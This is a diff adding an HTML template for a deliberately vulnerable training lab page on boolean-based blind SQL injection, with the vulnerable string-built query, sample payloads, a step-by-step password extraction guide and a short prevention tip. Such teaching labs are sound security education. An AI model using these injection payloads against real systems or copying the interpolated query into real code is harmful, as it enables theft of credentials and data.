@@ -1,0 +1,136 @@
+{% extends "../base.html" %}
+{% block content %}
+<div class="container">
+    <!-- Alert Banner -->
+    <div class="alert alert-danger alert-dismissible fade show">
+        <i class="fas fa-exclamation-triangle fa-2x me-3"></i>
+        <div>
+            <h4><strong>VULNERABLE LAB - BLIND SQLi</strong></h4>
+            <p class="mb-0">This demonstrates boolean-based blind SQL injection.</p>
+        </div>
+        <button type="button" class="btn-close" data-bs-dismiss="alert"></button>
+    </div>
+
+    <div class="row">
+        <div class="col-lg-8">
+            <div class="card">
+                <div class="card-header bg-warning text-dark">
+                    <h4 class="mb-0">
+                        <i class="fas fa-eye-slash"></i> Boolean-Based Blind SQLi Demo
+                    </h4>
+                </div>
+                <div class="card-body">
+                    <p class="lead">Find out if a user exists by observing True/False responses</p>
+                    
+                    <div class="alert alert-info">
+                        <h6><i class="fas fa-code"></i> Vulnerable Code</h6>
+                        <div class="card bg-dark text-success p-3">
+                            <pre><code>query = f"SELECT 1 FROM users WHERE username = '{user_input}'"</code></pre>
+                        </div>
+                    </div>
+
+                    <form method="GET" action="/blind-demo" class="mb-4">
+                        <div class="input-group">
+                            <span class="input-group-text">Username:</span>
+                            <input type="text" name="check" class="form-control form-control-lg" 
+                                   value="{{ check|default('admin') }}" placeholder="admin' OR '1'='1">
+                            <button class="btn btn-warning btn-lg" type="submit">
+                                <i class="fas fa-search"></i> Check User
+                            </button>
+                        </div>
+                    </form>
+
+                    <div class="alert alert-{{ 'success' if result and 'True' in result else 'danger' if 'False' in result else 'info' }}">
+                        <h5 class="mb-0"><i class="fas fa-check-circle"></i> {{ result }}</h5>
+                    </div>
+
+                    {% if check %}
+                    <div class="mt-4">
+                        <h6><i class="fas fa-lightbulb"></i> Try These Payloads</h6>
+                        <div class="card bg-light mb-2">
+                            <div class="card-body p-2">
+                                <p class="mb-1"><code>admin' OR '1'='1</code></p>
+                                <p class="small text-muted">Returns True (user exists)</p>
+                            </div>
+                        </div>
+                        <div class="card bg-light mb-2">
+                            <div class="card-body p-2">
+                                <p class="mb-1"><code>admin' AND '1'='2</code></p>
+                                <p class="small text-muted">Returns False (condition false)</p>
+                            </div>
+                        </div>
+                        <div class="card bg-light mb-2">
+                            <div class="card-body p-2">
+                                <p class="mb-1"><code>admin' AND LENGTH((SELECT password FROM users WHERE username='admin'))=8</code></p>
+                                <p class="small text-muted">Extract password length via True/False</p>
+                            </div>
+                        </div>
+                    </div>
+                    {% endif %}
+                </div>
+            </div>
+
+            <div class="card mt-4">
+                <div class="card-header bg-dark text-white">
+                    <h5 class="mb-0"><i class="fas fa-code"></i> Step-by-Step Extraction</h5>
+                </div>
+                <div class="card-body">
+                    <ol class="small">
+                        <li><strong>Check if user exists:</strong> <code>admin' OR '1'='1</code></li>
+                        <li><strong>Check condition:</strong> <code>admin' AND 1=2</code></li>
+                        <li><strong>Extract length:</strong> <code>admin' AND LENGTH(password)=8--</code></li>
+                        <li><strong>Extract character:</strong> <code>admin' AND SUBSTRING(password,1,1)='a'--</code></li>
+                        <li><strong>Repeat for each character...</strong></li>
+                    </ol>
+                </div>
+            </div>
+        </div>
+
+        <div class="col-lg-4">
+            <div class="card">
+                <div class="card-header bg-warning text-dark">
+                    <h5 class="mb-0"><i class="fas fa-book"></i> Blind SQLi Guide</h5>
+                </div>
+                <div class="card-body">
+                    <h6><i class="fas fa-bullseye"></i> Key Concepts</h6>
+                    <ul class="small">
+                        <li>No direct data output</li>
+                        <li>Observe application behavior</li>
+                        <li>Extract data bit by bit</li>
+                        <li>Very slow but effective</li>
+                    </ul>
+
+                    <hr>
+
+                    <h6><i class="fas fa-list"></i> Common Patterns</h6>
+                    <div class="card bg-light p-2 mb-2">
+                        <p class="small mb-1"><code>AND 1=1</code> - Always True</p>
+                    </div>
+                    <div class="card bg-light p-2 mb-2">
+                        <p class="small mb-1"><code>AND 1=2</code> - Always False</p>
+                    </div>
+                    <div class="card bg-light p-2 mb-2">
+                        <p class="small mb-1"><code>AND SUBSTRING(col,1,1)='a'</code> - Character check</p>
+                    </div>
+
+                    <hr>
+
+                    <h6><i class="fas fa-shield-alt"></i> Prevention</h6>
+                    <p class="small">
+                        Use parameterized queries. Never expose error details to users.
+                    </p>
+                </div>
+            </div>
+
+            <div class="card mt-4">
+                <div class="card-header bg-dark text-white">
+                    <h5 class="mb-0"><i class="fas fa-eye"></i> Query Inspector</h5>
+                </div>
+                <div class="card-body bg-dark text-success">
+                    <pre><code>{{ last_query }}</code></pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+{% endblock %}
